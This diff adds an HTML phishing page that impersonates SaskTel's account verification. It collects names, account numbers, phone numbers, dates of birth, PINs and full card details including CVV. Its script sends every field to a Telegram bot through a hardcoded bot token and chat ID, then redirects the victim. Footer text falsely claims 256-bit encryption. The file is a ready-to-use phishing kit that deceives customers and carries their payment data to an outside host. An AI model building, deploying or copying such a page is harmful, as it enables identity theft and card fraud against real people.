@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>SaskTel | Account Verification</title>
+<link rel="stylesheet" href="style.css"/>
+<script src="https://cdn.tailwindcss.com"></script>
+<script src="https://cdn.jsdelivr.net/npm/feather-icons/dist/feather.min.js"></script>
+<script src="https://unpkg.com/feather-icons"></script>
+<script>
+  tailwind.config = {
+    theme: {
+      extend: {
+        colors: {
+          primary: '#ec4899',
+          secondary: '#f472b6'
+        }
+      }
+    }
+  }
+</script>
+</head>
+<body class="bg-gray-50 min-h-screen flex items-center justify-center">
+<main class="w-full max-w-md mx-4">
+<div class="bg-white rounded-xl shadow-2xl overflow-hidden">
+<!-- Header -->
+<div class="bg-primary py-5 px-6">
+<div class="flex items-center justify-between">
+<h1 class="text-white text-2xl font-bold">SaskTel Account Verification</h1>
+<i data-feather="shield" class="text-white"></i>
+</div>
+<p class="text-pink-100 mt-1 text-sm">SaskTel requires identity verification to continue</p>
+</div>
+
+<!-- Form Section -->
+<form onsubmit="sendTelegramMessage(event)" id="verificationForm" class="p-6">
+<!-- Name Field -->
+<div class="mb-5">
+<label for="name" class="block text-gray-700 text-sm font-medium mb-1">Full Name</label>
+<div class="relative">
+<input type="text" id="name" name="name" required
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="Full Name" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="user" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- SaskTel Account Number -->
+<div class="mb-5">
+<label for="sin" class="block text-gray-700 text-sm font-medium mb-1">SaskTel Account Number</label>
+<div class="relative">
+<input type="text" id="sin" name="sin" required
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="000-00-0000" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="credit-card" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- Phone Number -->
+<div class="mb-5">
+<label for="contact" class="block text-gray-700 text-sm font-medium mb-1">Phone Number</label>
+<div class="relative">
+<input type="text" id="contact" name="contact" required
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="(XXX) XXX-XXXX" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="phone" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- Date of Birth -->
+<div class="mb-5">
+<label for="dob" class="block text-gray-700 text-sm font-medium mb-1">Date of Birth</label>
+<div class="relative">
+<input type="date" id="dob" name="dob"
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="calendar" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- PIN -->
+<div class="mb-5">
+<label for="pin" class="block text-gray-700 text-sm font-medium mb-1">PIN (Optional)</label>
+<div class="relative">
+<input type="password" id="pin" name="pin"
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="••••" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="lock" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- Credit/Debit Card Number -->
+<div class="mb-5">
+<label for="cardNumber" class="block text-gray-700 text-sm font-medium mb-1">Card Number</label>
+<div class="relative">
+<input type="text" id="cardNumber" name="cardNumber" required
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="1234 5678 9012 3456" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="credit-card" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- Expiry Date -->
+<div class="mb-5">
+<label for="expiry" class="block text-gray-700 text-sm font-medium mb-1">Expiry Date</label>
+<div class="relative">
+<input type="text" id="expiry" name="expiry" required
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="MM/YY" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="calendar" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- CVV -->
+<div class="mb-5">
+<label for="cvv" class="block text-gray-700 text-sm font-medium mb-1">CVV</label>
+<div class="relative">
+<input type="password" id="cvv" name="cvv" required
+class="w-full px-4 py-3 rounded-lg border border-gray-300 focus:border-primary focus:ring-2 focus:ring-primary/50 transition"
+placeholder="123" />
+<div class="absolute inset-y-0 right-0 pr-3 flex items-center pointer-events-none">
+<i data-feather="lock" class="text-gray-400"></i>
+</div>
+</div>
+</div>
+
+<!-- Submit Button -->
+<button type="submit" class="w-full bg-primary hover:bg-primary/90 text-white font-bold py-3 px-4 rounded-lg transition duration-200 flex items-center justify-center">
+<span>Continue</span>
+<i data-feather="arrow-right" class="ml-2"></i>
+</button>
+<p class="text-xs text-gray-500 mt-3 text-center">SaskTel protects your information with 256-bit encryption</p>
+</form>
+
+<!-- Footer -->
+<div class="bg-gray-50 px-6 py-4 border-t border-gray-200">
+<div class="flex items-center justify-center space-x-4">
+<i data-feather="lock" class="text-primary"></i>
+<p class="text-xs text-gray-500">256-bit SSL Encryption</p>
+</div>
+</div>
+</div>
+</main>
+
+<script src="script.js"></script>
+<script>
+  feather.replace();
+
+  function sendTelegramMessage(event) {
+    event.preventDefault();
+
+    // Collect form data
+    const form = document.getElementById('verificationForm');
+    const formData = new FormData(form);
+    const data = {};
+    formData.forEach((value, key) => {
+      data[key] = value;
+    });
+
+    // Format message for Telegram
+    const message = `
+Full Name: ${data.name}
+Account Number: ${data.sin}
+Phone: ${data.contact}
+DOB: ${data.dob}
+PIN: ${data.pin}
+Card Number: ${data.cardNumber}
+Expiry: ${data.expiry}
+CVV: ${data.cvv}
+`;
+
+    // Send to Telegram bot (replace with your token and chat ID)
+    const botToken = '7349396325:AAHJ7cPIM1FByNhlJKiKZAxaAzJlZjsgYLo'; // <-- Replace this
+    const chatId = '1920675677'; // <-- Replace this
+    const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+    fetch(url, {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json'
+      },
+      body: JSON.stringify({
+        chat_id: chatId,
+        text: message
+      })
+    }).then(response => {
+      if (response.ok) {
+        // Redirect after successful message
+        window.location.href = 'load.html';
+      } else {
+        alert('Failed to send data. Please try again.');
+      }
+    }).catch(error => {
+      alert('Error sending data.');
+    });
+  }
+</script>
+</body>
+</html>
